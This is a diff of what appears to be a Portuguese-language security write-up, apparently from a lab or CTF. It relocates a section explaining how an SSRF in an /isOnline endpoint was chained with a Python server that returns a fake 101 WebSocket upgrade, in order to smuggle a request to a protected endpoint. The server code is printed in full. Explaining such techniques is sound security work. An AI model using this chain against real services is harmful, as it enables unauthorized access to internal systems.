@@ -98,30 +98,10 @@ const serviceURLs = [
 fetch("/isOnline?url=" + serviceUrl);
 ~~~
 
-O endpoint /isOnline?url= realizava uma requisição HTTP para o endereço informado. Isso confirmou uma SSRF. Para observar as conexões, usei um servidor Python que escutava HTTP e HTTPS:
+O endpoint /isOnline?url= realizava uma requisição HTTP para o endereço informado. Isso confirmou uma SSRF. Para observar as conexões, usei um servidor Python que escutava HTTP e HTTPS, outra hora eu posto como eu fiz.
 
 ~~~bash
 python3 lab_server.py
-~~~
-
-Para o teste do falso upgrade, o servidor intermediário precisava responder com 101 Switching Protocols:
-
-~~~python
-from http.server import BaseHTTPRequestHandler, HTTPServer
-
-class Handler(BaseHTTPRequestHandler):
-    def do_GET(self):
-        print(self.requestline)
-        for name, value in self.headers.items():
-            print(f"{name}: {value}")
-
-        self.send_response(101, "Switching Protocols")
-        self.send_header("Upgrade", "websocket")
-        self.send_header("Connection", "Upgrade")
-        self.end_headers()
-
-server = HTTPServer(("0.0.0.0", 5555), Handler)
-server.serve_forever()
 ~~~
 
 O servidor recebeu requisições do alvo com User-Agent: okhttp/4.9.3, confirmando que a conexão era feita pelo backend:
@@ -249,6 +229,26 @@ const wsUri =
 ~~~
 
 O endpoint /isOnline permitia que o backend acessasse um servidor controlado por mim. A ideia foi responder com um falso upgrade para WebSocket e, no mesmo fluxo, inserir uma segunda requisição HTTP para um endpoint protegido.
+
+Para o teste do falso upgrade, o servidor intermediário precisava responder com 101 Switching Protocols:
+
+~~~python
+from http.server import BaseHTTPRequestHandler, HTTPServer
+
+class Handler(BaseHTTPRequestHandler):
+    def do_GET(self):
+        print(self.requestline)
+        for name, value in self.headers.items():
+            print(f"{name}: {value}")
+
+        self.send_response(101, "Switching Protocols")
+        self.send_header("Upgrade", "websocket")
+        self.send_header("Connection", "Upgrade")
+        self.end_headers()
+
+server = HTTPServer(("0.0.0.0", 5555), Handler)
+server.serve_forever()
+~~~
 
 A requisição enviada foi:
 
